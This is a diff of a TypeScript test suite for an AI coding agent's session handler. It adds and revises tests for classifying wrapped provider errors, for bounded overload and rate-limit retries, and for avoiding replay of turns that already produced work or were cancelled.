+      { format: 'non-status forbidden number', message: 'Error running remote compact task: {"code":"400","message":"unsupported input containing 403 tokens"}', partial: false, completedOnly: false },
+      { format: 'non-status timeout number', message: 'Error running remote compact task: {"code":"400","message":"unsupported input containing 504 tokens"}', partial: false, completedOnly: false },
+      { format: 'contextual allowed status', message: 'Error running remote compact task: {"code":"400","status_code":422}', partial: false, completedOnly: false },
+      { format: 'structured retry rejection', message: 'Error running remote compact task: {"code":"400"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 400 } }, partial: false, completedOnly: false },
+      { format: 'structured retry rate limit', message: 'Error running remote compact task: {"code":"400"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } }, partial: false, completedOnly: false },
+      { format: 'nested allowed statuses', message: 'Error running remote compact task: {"code":"400","status":400,"cause":{"status_code":422}}', partial: false, completedOnly: false },
+      { format: 'nested retry rate limit', message: 'Error running remote compact task: {"code":"400","status":429,"cause":{"status_code":400}}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } }, partial: false, completedOnly: false },
+      { format: 'nested shared retry rate limit', message: 'Error running remote compact task: {"code":"400","cause":{"code":"429"},"message":"request rejected (429)"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } }, partial: false, completedOnly: false },
+      { format: 'wrapped rate limit with exhausted retries', message: 'Error running remote compact task: {"code":"400","type":"rate_limit_error"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } }, partial: false, completedOnly: false },
+      { format: 'explicit bad gateway response', message: 'Error running remote compact task: HTTP 502 Bad Gateway {"code":"400"}', partial: false, completedOnly: false },
+      { format: 'explicit service unavailable response', message: 'Error running remote compact task: HTTP 503 Service is temporarily Unavailable {"code":"400"}', partial: false, completedOnly: false },
+      { format: 'model mentioning unsupported tool', message: 'Error running remote compact task: {"code":"400","message":"model returned unsupported tool type"}', partial: false, completedOnly: false },
+      { format: 'non-network terminated text', message: 'Error running remote compact task: {"code":"400","message":"unsupported field app_session_terminated"}', partial: false, completedOnly: false },
+      { format: 'nested allowed string code', message: 'Error running remote compact task: {"code":"400","cause":{"code":"500"}}', partial: false, completedOnly: false },
+      { format: 'nested allowed numeric code', message: 'Error running remote compact task: {"code":"400","cause":{"code":422}}', partial: false, completedOnly: false },
+      { format: 'request rejected allowed code', message: 'Error running remote compact task: {"code":"400","message":"request rejected (422)"}', partial: false, completedOnly: false },
+      { format: 'additional details', message: 'Error running remote compact task', additionalDetails: '{"error":{"code":"400"}}', partial: false, completedOnly: false },
+      { format: 'completion without error notification', message: 'Error running remote compact task: code: provider_invalid_request / 400', partial: false, completedOnly: true },
+    ])('recovers LiteLLM 400 from $format without replaying completed work', async ({ partial, completedOnly, ...sample }) => {
+      const { host, handle, events } = await start();
+      const h = host.getThreadHandlers()!;
+      const error = { message: sample.message, additionalDetails: sample.additionalDetails, codexErrorInfo: sample.codexErrorInfo ?? 'other' as const };
+      try {
+        if (partial) h.itemStarted!({ threadId: nativeId, turnId: 'turn-1',
+          item: { id: 'existing-work', type: 'commandExecution', command: 'echo done', cwd: '/repo' } });
+        compact(host);
+        if (!completedOnly) {
+          h.error!({ threadId: nativeId, turnId: 'turn-1', willRetry: false, error });
+          expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadFork)).toHaveLength(0);
+        }
+        h.turnCompleted!({ threadId: nativeId, turn: { id: 'turn-1', status: 'failed', error } });
+        await waitForExpectation(() => expect(handle.getCurrentTurnId?.()).toBe('turn-2'));
+        expect(host.request.mock.calls.find(([m]) => m === Method.ThreadFork)![1]).toMatchObject({
+          threadId: nativeId, modelProvider: 'cindy_summary', model: 'codex/gpt-6-astra',
+        });
+        expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)[1][1]).toMatchObject({
+          threadId: 'fork-thread-id', input: partial ? [] : [{ type: 'text', text: 'Finish my existing work.' }],
+        });
+        expect(events.some(e => e.type === 'error' && e.data.isTerminal)).toBe(false);
+        h.turnCompleted!({ threadId: 'fork-thread-id', turn: { id: 'turn-2', status: 'completed' } });
+        await waitForExpectation(() => expect(handle.isTurnRunning?.()).toBe(false));
+        expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadFork)).toHaveLength(1);
+      } finally { await handle.close(); }
+    });
+    it.each([
+      { message: 'code: provider_invalid_request / 4000' },
+      { message: '{"error":{"code":"400_invalid"}}' },
+      { message: 'code: provider_invalid_request / 400: request timed out' },
+      { message: 'code: provider_invalid_request / 400: invalid_encrypted_content' },
+      { message: '{"code":"400","message":"insufficient_quota"}' },
+      { message: '{"code":"400","type":"insufficient_balance_error"}' },
+      { message: 'code: provider_invalid_request / 400: insufficient_balance_error' },
+      { message: '{"code":"400","message":"402 Payment Required"}' },
+      { message: '{"code":"400","message":"upstream code: 402"}' },
+      { message: '{"code":"400","status":403}' },
+      { message: '{"code":"400","message":"upstream status_code=403"}' },
+      { message: '{"code":"400","status_code":504}' },
+      { message: '{"code":"400","message":"upstream status=504"}' },
+      { message: '{"code":"400","status":408}' },
+      { message: '{"code":"400","status":409}' },
+      { message: '{"code":"400","status":400,"cause":{"status_code":504}}' },
+      { message: '{"code":"400","status":400,"cause":{"status_code":409}}' },
+      { message: '{"code":"400","status":400,"cause":{"status_code":429}}' },
+      { message: '{"code":"400","message":"HTTP 400 wrapping upstream HTTP 504"}' },
+      { message: '{"code":"400","message":"HTTP 400 wrapping code: 529"}' },
+      { message: '{"code":"400","cause":{"code":"429","upstream":{"code":"529"}}}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } } },
+      { message: '{"code":"400","message":"request rejected (429); request rejected (529)"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } } },
+      { message: '{"code":"400","type":"billing_error"}' },
+      { message: '{"code":"400","message":"credit balance too low"}' },
+      { message: '{"code":"400","cause":{"code":"ECONNREFUSED"}}' },
+      { message: '{"code":"400","cause":{"code":"ENOTFOUND"}}' },
+      { message: '{"code":"400","cause":{"code":"EAI_AGAIN"}}' },
+      { message: '{"code":"400","cause":{"code":"ECONNRESET"}}' },
+      { message: '{"code":"400","cause":{"code":"EHOSTUNREACH"}}' },
+      { message: '{"code":"400","cause":{"code":"ENETUNREACH"}}' },
+      { message: '{"code":"400","cause":{"code":"UND_ERR_CONNECT_TIMEOUT"}}' },
+      { message: '{"code":"400","cause":{"code":"UND_ERR_SOCKET"}}' },
+      { message: '{"code":"400","cause":{"code":"ETIMEDOUT"}}' },
+      { message: '{"code":"400","cause":{"code":"ABORT_ERR"}}' },
+      { message: '{"code":"400","cause":{"code":"TimeoutError"}}' },
+      { message: '{"code":"400","cause":{"code":"AbortError"}}' },
+      { message: '{"code":"400","type":"permission_error"}' },
+      { message: '{"code":"400","type":"permission_error"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"400","message":"Invalid model name"}' },
+      { message: '{"code":"400","message":"Invalid model name"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"400"}', codexErrorInfo: 'cyberPolicy' },
+      { message: '{"code":"400","type":"rate_limit_error"}' },
+      { message: '{"code":"400","type":"rate_limit_error"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"400","type":"connection_error"}' },
+      { message: '{"code":"400","type":"connection_error"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"400","type":"connection_error"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } } },
+      { message: '{"code":"400","message":"upstream unreachable"}' },
+      { message: '{"code":"400","message":"fetch failed"}' },
+      { message: '{"code":"400","message":"socket hang up"}' },
+      { message: '{"code":"400","message":"EPIPE"}' },
+      { message: '{"code":"400","message":"Connection error"}' },
+      { message: '{"code":"400","message":"AggregateError"}' },
+      { message: '{"code":"400","message":"OpenAI Responses stream ended before a terminal response event"}' },
+      { message: '{"code":"400","message":"upstream stream error: terminated"}' },
+      { message: '{"code":"400","message":"Gateway Time-out"}' },
+      { message: '{"code":"400","message":"Reconnecting... 2/5"}' },
+      { message: '{"code":"400","type":"content_policy_violation"}' },
+      { message: '{"code":"400","type":"content_policy_violation"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"400","type":"model_not_found"}' },
+      { message: '{"code":"400","type":"model_not_found"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"500"}' },
+      { message: 'request rejected (500)' },
+      { message: '{"code":"400","message":"request rejected (504)"}' },
+      { message: '{"code":"400","cause":{"code":"504"}}' },
+      { message: '{"code":"400","cause":{"code":504}}' },
+      { message: '{"code":"400","cause":{"code":"408"}}' },
+      { message: '{"code":"400","cause":{"code":409}}' },
+      { message: '{"code":"400","cause":{"code":"429","upstream":{"code":"504"}}}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } } },
+      { message: '{"code":"400","type":"authentication_error"}' },
+      { message: '{"code":"400","type":"unauthorized"}' },
+      { message: '{"code":"400","message":"Unauthorized"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"400","message":"invalid token"}' },
+      { message: '{"code":"400","message":"鉴权失败"}' },
+      { message: '{"code":"400","message":"令牌无效"}' },
+      { message: '{"code":"400"}', codexErrorInfo: { httpConnectionFailed: { httpStatusCode: 401 } } },
+      { message: '{"code":"400"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 504 } } },
+      { message: '{"code":"400"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 403 } } },
+      { message: '{"code":"400"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 402 } } },
+      { message: '{"code":"400"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 401 } } },
+      { message: '{"code":"400"}', codexErrorInfo: { responseStreamConnectionFailed: { httpStatusCode: 400 } } },
+      { message: '{"code":"400"}', codexErrorInfo: { responseStreamDisconnected: { httpStatusCode: 400 } } },
+      { message: '{"code":"400"}', codexErrorInfo: { responseStreamDisconnected: {} } },
+      { message: '{"code":"400"}', codexErrorInfo: 'usageLimitExceeded' },
+      { message: '{"code":"400","type":"request_too_large"}' },
+      { message: '{"code":"400","type":"request_too_large"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"400","type":"overloaded_error"}' },
+      { message: '{"code":"400"}', codexErrorInfo: 'serverOverloaded' },
+      { message: '{"code":"400","message":"model: glm-x not found"}' },
+      { message: '{"code":"400","message":"model: glm-x not found"}', codexErrorInfo: 'badRequest' },
+      { message: '{"code":"400","message":"The model `x` does not exist or you do not have access"}' },
+    ] as const)('keeps unsafe or non-status LiteLLM errors terminal: %j', async (sample) => {
+      const { host, handle, events } = await start();
+      try {
+        compact(host);
+        fail(host, 'turn-1', {
+          message: `Error running remote compact task: ${sample.message}`,
+          codexErrorInfo: sample.codexErrorInfo ?? 'other',
+        });
+        await waitForExpectation(() => expect(events.some(e => e.type === 'error' && e.data.isTerminal)).toBe(true));
+        expect(handle.isTurnRunning?.()).toBe(false);
+        expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadFork)).toHaveLength(0);
+        expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toHaveLength(1);
+      } finally { await handle.close(); }
+    });
+    it('preserves bounded capacity backoff for LiteLLM wrappers before model work', async () => {
+      const { host, handle, events } = await start();
+      vi.useFakeTimers();
+      try {
+        const error = { message: '{"code":"400"}', codexErrorInfo: 'serverOverloaded' as const };
+        for (let attempt = 1; attempt <= 5; attempt++) {
+          const turnId = handle.getCurrentTurnId?.() ?? '';
+          fail(host, turnId, error);
+          await vi.advanceTimersByTimeAsync(0);
+          expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadFork)).toHaveLength(0);
+          expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toHaveLength(attempt);
+          if (attempt <= 4) {
+            expect(events.filter(e => e.type === 'error').at(-1)?.data).toMatchObject({
+              isTerminal: false, willRetry: true, message: expect.stringContaining(`auto-retry ${attempt}/4`),
+            });
+            await vi.advanceTimersByTimeAsync(40_000);
+            expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toHaveLength(attempt + 1);
+            expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart).at(-1)![1]).toMatchObject({
+              threadId: nativeId, input: [{ type: 'text', text: 'Finish my existing work.' }],
+            });
+          } else {
+            await vi.advanceTimersByTimeAsync(40_000);
+            expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toHaveLength(5);
+            expect(events.some(e => e.type === 'error' && e.data.isTerminal)).toBe(true);
+            expect(handle.isTurnRunning?.()).toBe(false);
+          }
+        }
+      } finally { await handle.close(); vi.useRealTimers(); }
+    });
+    it('retains a recorded summary recovery when completion has no replacement error', async () => {
+      const { host, handle } = await start();
+      try {
+        compact(host);
+        const h = host.getThreadHandlers()!;
+        h.error!({ threadId: nativeId, turnId: 'turn-1', willRetry: false,
+          error: { message: '{"code":"400"}', codexErrorInfo: 'other' } });
+        h.turnCompleted!({ threadId: nativeId, turn: { id: 'turn-1', status: 'failed' } });
+        await waitForExpectation(() => expect(handle.getCurrentTurnId?.()).toBe('turn-2'));
+        expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadFork)).toHaveLength(1);
+      } finally { await handle.close(); }
+    });
+    it.each([
+      { message: '{"code":"400","type":"insufficient_balance_error"}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400"}', codexErrorInfo: 'usageLimitExceeded' as const },
+      { message: '{"code":"400","status":403}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400","status_code":504}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400"}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 504 } } },
+      { message: '{"code":"400","type":"unauthorized"}', codexErrorInfo: 'badRequest' as const },
+      { message: '{"code":"400","status":400,"cause":{"status_code":504}}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400","type":"billing_error"}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400","cause":{"code":"EAI_AGAIN"}}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400","type":"permission_error"}', codexErrorInfo: 'badRequest' as const },
+      { message: '{"code":"400","message":"Invalid model name"}', codexErrorInfo: 'other' as const },
+      { message: 'Error running remote compact task', additionalDetails: '{"code":"400","message":"Invalid model name"}', codexErrorInfo: 'badRequest' as const },
+      { message: '{"code":"400"}', codexErrorInfo: 'cyberPolicy' as const },
+      { message: '{"code":"400","type":"rate_limit_error"}', codexErrorInfo: 'other' as const },
+      { message: 'Error running remote compact task', additionalDetails: '{"code":"400","cause":{"code":"504"}}', codexErrorInfo: 'badRequest' as const },
+      { message: '{"code":"400","cause":{"code":409}}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400","message":"request rejected (409)"}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400","message":"upstream unreachable"}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400","type":"content_policy_violation"}', codexErrorInfo: 'other' as const },
+      { message: 'Error running remote compact task', additionalDetails: '{"code":"400","type":"model_not_found"}', codexErrorInfo: 'badRequest' as const },
+      { message: 'Error running remote compact task', additionalDetails: '{"code":"400","type":"connection_error"}', codexErrorInfo: 'badRequest' as const },
+      { message: '{"code":"400","cause":{"code":"429","upstream":{"code":"529"}}}', codexErrorInfo: { responseTooManyFailedAttempts: { httpStatusCode: 429 } } },
+      { message: 'Error running remote compact task', additionalDetails: '{"code":"400","type":"request_too_large"}', codexErrorInfo: 'badRequest' as const },
+      { message: '{"code":"400","type":"overloaded_error"}', codexErrorInfo: 'other' as const },
+      { message: '{"code":"400"}', codexErrorInfo: 'serverOverloaded' as const },
+      { message: 'Error running remote compact task', additionalDetails: '{"code":"400","message":"model: glm-x not found"}', codexErrorInfo: 'badRequest' as const },
+      { message: '{"code":"400","message":"The model `x` does not exist"}', codexErrorInfo: 'other' as const },
+    ])('rechecks a recorded summary recovery against the authoritative error: %j', async (error) => {
+      const { host, handle, events } = await start();
+      try {
+        compact(host);
+        const h = host.getThreadHandlers()!;
+        h.error!({ threadId: nativeId, turnId: 'turn-1', willRetry: false,
+          error: { message: '{"code":"400"}', codexErrorInfo: 'other' } });
+        h.turnCompleted!({ threadId: nativeId, turn: { id: 'turn-1', status: 'failed', error } });
+        await waitForExpectation(() => expect(events.some(e => e.type === 'error' && e.data.isTerminal)).toBe(true));
+        expect(handle.isTurnRunning?.()).toBe(false);
+        expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadFork)).toHaveLength(0);
+        expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toHaveLength(1);
+      } finally { await handle.close(); }
     });
     it.skipIf(process.platform !== 'win32')('inherits Review read tools on a history fork without sending start-only parameters', async () => {
       const workingDir = await fs.mkdtemp(path.join(os.tmpdir(), 'codex-review-fork-'));
@@ -11768,7 +13174,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         ),
       ).toBe(false);
 
-      // 原 WS turn 的迟到终态已落墓碑，不得把 HTTP 重投收口掉。
       handlers.turnCompleted({
         threadId: 'start-thread-id',
         turn: {
@@ -12260,17 +13665,95 @@ describe('CodexAgent MCP thread context hooks', () => {
       expect(armCodexHttpRecovery).toHaveBeenCalledTimes(1);
       await handle.close();
     });
+
+    it('continues native history with empty input once when unsupported_persisted_item_context occurs after partial output', async () => {
+      const RUSTPONSES_ERROR = JSON.stringify({
+        type: 'error',
+        error: {
+          message: 'Persisted response contains hosted-tool, compaction, or unverifiable hidden reasoning state that Rustponses cannot replay. Start a new response or use the Python Responses service for this continuation.',
+          type: 'invalid_request_error',
+          param: 'previous_response_id',
+          code: 'unsupported_persisted_item_context',
+        },
+        status: 400,
+      });
+      const armCodexHttpRecovery = vi.fn(() => 'unsupported_persisted_item_context');
+      const agent = new CodexAgent(createDeps({}, { armCodexHttpRecovery }));
+      const host = installRecoveryHost(agent);
+      const handle = await agent.startSession({
+        sessionId: 'session-ws-rustponses-continue',
+        model: 'gpt-6.1-sol',
+        workingDir: '/repo',
+      });
+      const events: AgentEvent[] = [];
+      void (async () => {
+        for await (const event of handle.events()) events.push(event);
+      })();
+
+      await handle.send({ type: 'user', content: '继续排查' });
+      const handlers = host.getThreadHandlers();
+      if (!handlers?.error || !handlers.turnCompleted || !handlers.agentMessageDelta) {
+        throw new Error('expected handlers');
+      }
+
+      handlers.agentMessageDelta({
+        threadId: 'start-thread-id',
+        turnId: 'turn-1',
+        itemId: 'msg-1',
+        delta: '我查一下前端配置。',
+      });
+      handlers.error({
+        threadId: 'start-thread-id',
+        turnId: 'turn-1',
+        willRetry: false,
+        error: {
+          message: RUSTPONSES_ERROR,
+          codexErrorInfo: 'other',
+        },
+      });
+      handlers.turnCompleted({
+        threadId: 'start-thread-id',
+        turn: {
+          id: 'turn-1',
+          status: 'failed',
+          error: { message: RUSTPONSES_ERROR, codexErrorInfo: 'other' },
+        },
+      });
+
+      await waitForExpectation(() => {
+        const turnStarts = host.request.mock.calls.filter(([method]) => method === Method.TurnStart);
+        expect(turnStarts).toHaveLength(2);
+        expect(turnStarts[1]?.[1]).toMatchObject({ threadId: 'start-thread-id', input: [] });
+        expect(handle.getCurrentTurnId?.()).toBe('turn-2');
+      });
+      expect(armCodexHttpRecovery).toHaveBeenCalledTimes(1);
+      expect(events.some((event) => event.type === 'error' && event.data.isTerminal === true)).toBe(false);
+
+      handlers.error({
+        threadId: 'start-thread-id',
+        turnId: 'turn-2',
+        willRetry: false,
+        error: { message: RUSTPONSES_ERROR, codexErrorInfo: 'other' },
+      });
+      handlers.turnCompleted({
+        threadId: 'start-thread-id',
+        turn: {
+          id: 'turn-2',
+          status: 'failed',
+          error: { message: RUSTPONSES_ERROR, codexErrorInfo: 'other' },
+        },
+      });
+
+      await waitForExpectation(() => {
+        expect(events.some((event) => event.type === 'error' && event.data.isTerminal === true)).toBe(true);
+      });
+      expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart)).toHaveLength(2);
+      expect(armCodexHttpRecovery).toHaveBeenCalledTimes(1);
+      await handle.close();
+    });
   });
 
-  // ── 服务过载（模型容量不足）退避重投 ──────────────────────────────────────
-  //
-  // `Selected model is at capacity` 是 OpenAI 侧的服务槽位不足：app-server 不做
-  // 任何重试就把 turn 判死（openai/codex#22390 至今 open）。这组用例锁三件事：
-  //  1. 无产出的 turn 被容量拒绝时自动重投，且期间不收口成失败；
-  //  2. 重投预算不会被"重投自己开出的新 turn"续满（否则容量故障期烧光额度）；
-  //  3. 已有产出的 turn 绝不自动重放（会让模型重做已完成的工作）。
   describe('overload auto-retry', () => {
-    /** 只让 turn/start 计数并返回递增 turn id，便于断言重投次数。 */
     function installCapacityHost(agent: CodexAgent): ReturnType<typeof installFakeHost> {
       let turnSeq = 0;
       return installFakeHost(agent, (method) => {
@@ -12309,18 +13792,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       return host.request.mock.calls.filter(([method]) => method === Method.TurnStart).length;
     }
 
-    /**
-     * 让**当前**这个 turn 被容量拒绝，然后走完一档退避。
-     *
-     * 必须取实时的 currentTurnId：重投会开出新 turn（由 handleTurnStartResp 装上），
-     * 写死 id 的话第二次之后的 error 会被 `stale codex terminal error ignored`
-     * 挡掉，测试就测不到重投链。
-     *
-     * 刻意不手动补发 turnStarted：重投响应已经维护好 currentTurnId，多补一次会命中
-     * 歧义 started 的缓冲对账路径（issue #677 引入），把 error 排进缓冲队列。
-     * "turnStarted 不得重置重投预算"这条不变量由下面的预算用例本身兜住——一旦被
-     * 重置，预算就永远续满，那些用例会跑不完。
-     */
     async function rejectCurrentTurnForCapacity(
       handle: AgentSessionHandle,
       handlers: ThreadEventHandlers,
@@ -12361,11 +13832,8 @@ describe('CodexAgent MCP thread context hooks', () => {
           willRetry: false,
           error: { message: CAPACITY_MESSAGE },
         });
-        // 让事件队列的 for-await 消费者跑起来；0ms 不足以触发退避计时器（最短
-        // 一档 1.5s），所以此刻断言到的必须是"重试中"而不是重投结果。
         await vi.advanceTimersByTimeAsync(0);
 
-        // 透出的必须是非终止状态 + 进度，且**没有** isRunning:false 的收口。
         const errorEvents = events.filter((e) => e.type === 'error');
         expect(errorEvents).toHaveLength(1);
         expect(errorEvents[0].data).toMatchObject({ isTerminal: false, willRetry: true });
@@ -12374,7 +13842,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           events.some((e) => e.type === 'status' && (e.data as { isRunning?: boolean }).isRunning === false),
         ).toBe(false);
 
-        // 退避（首档 2s ±25%）后重投同一份 turnParams。
         await vi.advanceTimersByTimeAsync(3_000);
         expect(turnStartCount(host)).toBe(2);
 
@@ -12384,7 +13851,7 @@ describe('CodexAgent MCP thread context hooks', () => {
       }
     });
 
-    it('retries a zero-output terminal 429 after the daemon exhausts its own retry budget', async () => {
+    it.each([false, true])('retries a terminal 429 after native retries (input recorded: %s)', async (inputRecorded) => {
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -12403,6 +13870,10 @@ describe('CodexAgent MCP thread context hooks', () => {
           for await (const event of handle.events()) events.push(event);
         })();
 
+        if (inputRecorded) handlers.itemCompleted?.({
+          threadId: 'start-thread-id', turnId: 'turn-1',
+          item: { id: 'user-input', type: 'userMessage', text: 'hello' },
+        });
         handlers.error({
           threadId: 'start-thread-id',
           turnId: 'turn-1',
@@ -12439,6 +13910,8 @@ describe('CodexAgent MCP thread context hooks', () => {
 
         await vi.advanceTimersByTimeAsync(20_000);
         expect(turnStartCount(host)).toBe(2);
+        expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart).at(-1)?.[1])
+          .toMatchObject({ input: inputRecorded ? [] : [{ type: 'text', text: 'hello' }] });
 
         await handle.close();
       } finally {
@@ -12537,8 +14010,6 @@ describe('CodexAgent MCP thread context hooks', () => {
             }
           }
 
-          // 两类错误共享同一 logical send 的 attempt：策略切换不能各自续满预算。
-          // 顺序不同只会选择当前 policy 的上限，绝不会叠成 4 + 2 次外层重投。
           expect(turnStartCount(host)).toBe(expectedTurnStarts);
           expect(
             events.filter(
@@ -12555,11 +14026,19 @@ describe('CodexAgent MCP thread context hooks', () => {
       },
     );
 
-    it('does not outer-retry a terminal 429 after the turn produced output', async () => {
+    it.each(['reasoning', 'tool'])('does not outer-retry a terminal 429 after %s', async (progress) => {
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
-        const host = installCapacityHost(agent);
+        let starts = 0;
+        let counter = 0;
+        const runCounterTool = () => { counter += 1; };
+        const host = installFakeHost(agent, (method) => {
+          if (method !== Method.TurnStart) return undefined;
+          starts += 1;
+          if (starts > 1 && progress === 'tool') runCounterTool();
+          return { turn: { id: `turn-${starts}` } };
+        });
         const handle = await agent.startSession({
           sessionId: 'session-terminal-rate-limit-output',
           model: 'gpt-5.4',
@@ -12568,14 +14047,16 @@ describe('CodexAgent MCP thread context hooks', () => {
         await handle.send({ type: 'user', content: 'hello' });
 
         const handlers = host.getThreadHandlers();
-        if (!handlers?.error || !handlers.reasoningTextDelta) {
+        if (!handlers?.error || !handlers.reasoningTextDelta || !handlers.itemCompleted) {
           throw new Error('expected handlers');
         }
-        handlers.reasoningTextDelta({
-          threadId: 'start-thread-id',
-          turnId: 'turn-1',
-          delta: 'already working',
-        } as never);
+        if (progress === 'tool') {
+          runCounterTool();
+          handlers.itemCompleted({ threadId: 'start-thread-id', turnId: 'turn-1',
+            item: { id: 'counter-tool', type: 'commandExecution', command: 'increment fixture counter', status: 'completed' } });
+        } else {
+          handlers.reasoningTextDelta({ threadId: 'start-thread-id', turnId: 'turn-1', delta: 'already working' } as never);
+        }
         handlers.error({
           threadId: 'start-thread-id',
           turnId: 'turn-1',
@@ -12590,6 +14071,7 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(40_000);
 
         expect(turnStartCount(host)).toBe(1);
+        if (progress === 'tool') expect(counter).toBe(1);
         expect(handle.isTurnRunning?.()).toBe(false);
 
         await handle.close();
@@ -12651,15 +14133,11 @@ describe('CodexAgent MCP thread context hooks', () => {
           for await (const event of handle.events()) events.push(event);
         })();
 
-        // 每次重投都又被容量拒绝。前 4 次各消耗一档预算，第 5 次预算已空 →
-        // 落回终止错误。
         for (let i = 0; i < 5; i += 1) {
           await rejectCurrentTurnForCapacity(handle, handlers);
         }
 
-        // 1 次原始投递 + 最多 4 次重投 = 5 次 turn/start，绝不能更多。
         expect(turnStartCount(host)).toBe(1 + 4);
-        // 预算耗尽后必须落回终止错误 + Done，让上层能收口。
         const terminal = events.filter(
           (e) => e.type === 'error' && (e.data as { isTerminal?: boolean }).isTerminal === true,
         );
@@ -12689,7 +14167,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         const handlers = host.getThreadHandlers();
         if (!handlers?.error || !handlers.turnStarted) throw new Error('expected handlers');
         handlers.turnStarted({ turn: { id: 'turn-1' } } as never);
-        // 模型已经开始写东西 → 整体重放不再等价于原请求。
         handlers.reasoningTextDelta?.({
           threadId: 'start-thread-id',
           turnId: 'turn-1',
@@ -12720,6 +14197,49 @@ describe('CodexAgent MCP thread context hooks', () => {
       }
     });
 
+    it.each([
+      ['a file change', { id: 'patch-1', type: 'fileChange' }, 1, 40_000],
+      ['an item of unknown type', {}, 1, 40_000],
+      ['the userMessage echo', { id: 'item-echo', type: 'userMessage' }, 2, 3_000],
+    ])('counts %s dropped at the line limit as produced output only when it is model work', async (
+      _case,
+      item,
+      expectedTurnStarts,
+      advanceMs,
+    ) => {
+      vi.useFakeTimers();
+      try {
+        const agent = new CodexAgent(createDeps());
+        const host = installCapacityHost(agent);
+        const handle = await agent.startSession({
+          sessionId: 'session-overload-omitted-item',
+          model: 'gpt-5.4',
+          workingDir: '/repo',
+        });
+        await handle.send({ type: 'user', content: 'hello' });
+
+        const handlers = host.getThreadHandlers();
+        if (!handlers?.error || !handlers.turnStarted || !handlers.itemOmitted) throw new Error('expected handlers');
+        handlers.turnStarted({ turn: { id: 'turn-1' } } as never);
+        handlers.itemOmitted({ threadId: 'start-thread-id', turnId: 'turn-1', phase: 'completed', item });
+        await vi.advanceTimersByTimeAsync(0);
+
+        handlers.error({
+          threadId: 'start-thread-id',
+          turnId: 'turn-1',
+          willRetry: false,
+          error: { message: CAPACITY_MESSAGE },
+        });
+        await vi.advanceTimersByTimeAsync(advanceMs);
+
+        expect(turnStartCount(host)).toBe(expectedTurnStarts);
+
+        await handle.close();
+      } finally {
+        vi.useRealTimers();
+      }
+    });
+
     it('cancels a pending overload retry when the user stops the turn', async () => {
       vi.useFakeTimers();
       try {
@@ -12741,7 +14261,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           error: { message: CAPACITY_MESSAGE },
         });
 
-        // Stop 必须在重投等待期间也生效（此时 turn 已死、currentTurnId 为 null）。
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(40_000);
         expect(turnStartCount(host)).toBe(1);
@@ -12774,8 +14293,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           error: { message: CAPACITY_MESSAGE },
         });
 
-        // 退避等待期间上层撤单（coordinator 撤回 / 超时）。这条路径不经过
-        // handle.abort()，重投前必须自己再确认一次取消信号。
         controller.abort();
         await vi.advanceTimersByTimeAsync(40_000);
         expect(turnStartCount(host)).toBe(1);
@@ -12787,9 +14304,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('interrupts the turn when cancellation lands while the retry RPC is in flight', async () => {
-      // RPC 在途期间的取消是最危险的窗口：计时器已清，cancelOverloadRetry 无从
-      // 取消；abort() 又因 currentTurnId 仍是 null 而直接返回。若照常激活，一个
-      // 已被用户撤销的 turn 会真的跑起来并执行工具（review #844 P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -12798,7 +14312,6 @@ describe('CodexAgent MCP thread context hooks', () => {
